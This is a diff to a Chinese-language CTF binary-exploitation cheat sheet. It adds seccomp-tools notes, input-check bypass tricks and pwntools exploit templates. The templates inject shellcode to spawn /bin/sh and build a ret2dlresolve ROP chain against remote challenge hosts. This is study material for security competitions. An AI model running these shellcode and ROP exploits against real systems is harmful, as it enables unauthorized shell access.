@@ -1,4 +1,4 @@
-# Libc
+# libc
 
 
 
@@ -60,7 +60,7 @@ checksec pwn
 
 
 
-# 汇编代码
+# 汇编指令
 
 
 
@@ -105,6 +105,8 @@ objdump -T libc.so.6 | grep puts # got
 nm -D libc.so.6 | grep stdout
 
 vmmap # libc
+
+seccomp-tools dump ./pwn # libseccomp.so
 ```
 
 
@@ -132,6 +134,36 @@ libc.sym["system"]
 
 
 
+# sandbox
+
+
+
+## seccomp
+
+
+
+### 1. secommp-tools
+
+
+
+#### 1.1 原理
+
+**seccomp-tools**的原理是用`ptrace`启动程序让它正常跑起来，并`trace`目标程序
+
+然后捕获`ptrace`系统调用，从该`syscall`的参数里拿到`struct sock_fprog`原始`BPF`指令数组，`BPF`反汇编成可读的`seccomp`规则也就是`disasm`
+
+最后直接`detach /kill`进程
+
+
+
+#### 1.2 模板
+
+```shell
+seccomp-tools dump ./pwn
+```
+
+
+
 # 脚本库
 
 
@@ -154,7 +186,7 @@ rand = libc.rand()
 
 
 
-## read覆盖
+## read()覆盖
 
 ```c
 read(0,s[40],sizeof(s)) // 会覆盖s末尾的\x00
@@ -162,6 +194,37 @@ read(0,s[40],sizeof(s)) // 会覆盖s末尾的\x00
 
 ```c
 fgets(s[40],sizeof(s),stdin) // 不会覆盖s末尾的\x00 -> fgets读取输入后会追加\x00 -> 边界清晰
+```
+
+
+
+## strstr()绕过
+
+```c
+if strstr(buf, "kale") {exit(0);} // 抓取第一个"kale"
+```
+
+```python
+payload = b"\x00" + b"kale" # strstr() 读到\x00会停止
+```
+
+
+
+## 负数绕过
+
+
+
+### 1. 例子一
+
+```python
+if i > 2: exit
+s[i] = 1
+if s[12] == 1: backdoor()
+```
+
+```shell
+i ≡ 12 mod 2**64
+i = 12 - 2**64 = 12 - 18,446,744,073,709,551,616 = -18,446,744,073,709,551,604
 ```
 
 
@@ -226,7 +289,7 @@ bytes([i]) # i ∈ (0,256)
 
 
 
-# Shellcode
+# shellcode
 
 
 
@@ -247,6 +310,7 @@ payload += p64(backdoor_elf_addr)
 r.sendlineafter("> \n".encode(), payload)
 
 r.interactive()
+r.close()
 ```
 
 
@@ -268,6 +332,63 @@ payload = asm(shellcode)
 r.sendlineafter("> \n".encode(), payload)
 
 r.interactive()
+r.close()
+```
+
+
+
+### 1.3 获取Shell（自动）
+
+```python
+from pwn import *
+
+context(os="linux", arch="amd64")
+
+r = remote("localhost", 8080)
+
+payload = asm(shellcraft.sh())
+
+r.send(payload)
+
+r.interactive()
+r.close()
+```
+
+
+
+### 1.4 获取Shell（手动）
+
+```python
+from pwn import *
+
+context.os = "linux"
+context.arch = "amd64"
+context.log_level = "debug"
+
+r = remote("115.231.235.113", 30248)
+# r = process(["./pwn"])
+
+# execve("/bin/sh", NULL, NULL)
+shellcode = asm(f'''
+    xor rsi, rsi          # rsi = 0, argv = NULL
+    mov rbx, {hex(u64(b'/bin/sh\x00'))}   # rbx = "/bin/sh" (null-terminated)
+    push rbx              # 字符串入栈
+    mov rdi, rsp          # rdi 指向 "/bin/sh"
+    xor rdx, rdx          # rdx = 0, envp = NULL
+    push 59
+    pop rax               # rax = 59, execve
+    syscall
+''')
+
+jump_rax_elf_addr = 0x400485
+padding = 0x30 + 0x8
+
+payload = shellcode.ljust(padding, b'a') + p64(jump_rax_elf_addr)
+
+r.sendline(payload)
+
+r.interactive()
+r.close()
 ```
 
 
@@ -467,4 +588,67 @@ https://www.cnblogs.com/37blog/p/17808141.html
 
 ```html
 https://www.cnblogs.com/37blog/p/17808141.html
+```
+
+
+
+# ret2dlresolve
+
+
+
+## 模板
+
+```python
+from pwn import *
+
+context.os = "linux"
+context.arch = "amd64"
+# context.log_level = "debug"
+
+r = remote("110.42.47.164", 28215)
+# r = process(["./pwn_patched"])
+
+elf = ELF("./pwn_patched")
+libc = ELF("./libc.so.6")
+rop = ROP([elf])
+
+# gdb.attach(r, """
+# b *0x40139c
+# """)
+
+pop_rdi_ret_elf_addr = rop.find_gadget(["pop rdi", "ret"])[0]
+
+bss_elf_addr = 0x404040
+my_bss_elf_addr = 0x404040 + 0xe10
+
+stdout_got_elf_addr = 0x404040
+plt_elf_addr = 0x401020
+
+shellcode_elf_addr = 0x40138B
+go_elf_addr = 0x401364
+ret_elf_addr = 0x401387
+
+payload = cyclic(0x50)
+payload += p64(my_bss_elf_addr)
+payload += p64(shellcode_elf_addr)
+r.send(payload)
+
+sleep(2)
+
+dl = Ret2dlresolvePayload(elf, symbol="puts", args=[stdout_got_elf_addr], data_addr=my_bss_elf_addr - 0x50)
+
+payload = dl.payload.ljust(0x50, b"\x00")
+payload += p64(my_bss_elf_addr)
+payload += p64(pop_rdi_ret_elf_addr) + p64(stdout_got_elf_addr) + p64(plt_elf_addr) + p64(dl.reloc_index)
+payload += p64(go_elf_addr)
+r.send(payload)
+
+stdout_got_libc_addr = u64(r.recvn(6).ljust(8, b"\x00"))
+libc_base_addr = stdout_got_libc_addr - 0x21b780
+
+print("stdout_got_libc_addr", hex(stdout_got_libc_addr))
+print("libc_base_addr", hex(libc_base_addr))
+
+r.interactive()
+r.close()
 ```
